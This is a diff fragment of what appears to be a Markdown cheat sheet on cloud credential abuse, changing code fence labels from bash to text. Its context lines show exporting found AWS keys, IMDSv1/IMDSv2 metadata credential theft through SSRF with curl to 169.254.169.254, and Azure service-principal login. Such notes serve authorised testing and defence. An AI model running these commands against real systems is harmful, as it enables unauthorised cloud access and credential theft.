@@ -116,7 +116,7 @@ eyJhbGciOiJSUzI1...     # decode kid claim to see issuer
 
 ## AWS — read-only validation (the safe first step)
 
-```bash
+```text
 # Set credential
 export AWS_ACCESS_KEY_ID="AKIA..."
 export AWS_SECRET_ACCESS_KEY="..."
@@ -214,7 +214,7 @@ aws sts get-caller-identity  # should now show OTHER_ACCT
 
 ## AWS IMDSv1 / IMDSv2 abuse via SSRF
 
-```bash
+```text
 # IMDSv1 (legacy, still common — straight GET):
 curl http://169.254.169.254/latest/meta-data/iam/security-credentials/
 
@@ -236,7 +236,7 @@ curl -H "X-aws-ec2-metadata-token: $TOKEN" http://169.254.169.254/latest/meta-da
 
 ## Azure — credential validation
 
-```bash
+```text
 # Login with a credential
 az login --service-principal -u <appId> -p <password> --tenant <tenantId>
 # OR with managed identity (from inside Azure VM)
